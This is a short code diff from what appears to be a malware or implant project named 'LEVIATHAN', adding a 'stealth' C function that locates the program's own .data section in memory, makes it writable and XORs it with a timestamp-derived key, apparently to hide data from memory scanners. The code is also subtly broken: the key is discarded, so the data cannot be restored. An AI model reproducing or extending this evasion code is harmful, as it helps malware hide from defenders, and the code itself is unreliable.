@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — stealth/heap_encrypt.c
+#include "../include/leviathan.h"
+void lv_heap_encrypt(void){u8 k[32];for(int i=0;i<32;i++)k[i]=(u8)(__rdtsc()&0xFF);HMODULE s=GetModuleHandleA(0);IMAGE_DOS_HEADER*d=(IMAGE_DOS_HEADER*)s;IMAGE_NT_HEADERS*n=(IMAGE_NT_HEADERS*)((u8*)s+d->e_lfanew);IMAGE_SECTION_HEADER*sec=IMAGE_FIRST_SECTION(n);for(int i=0;i<n->FileHeader.NumberOfSections;i++){if(memcmp(sec[i].Name,".data",5)==0){u8*db=(u8*)s+sec[i].VirtualAddress;u32 ds=sec[i].Misc.VirtualSize;DWORD o;VirtualProtect(db,ds,4,&o);for(u32 j=0;j<ds;j++)db[j]^=k[j%32];VirtualProtect(db,ds,o,&o);}}}
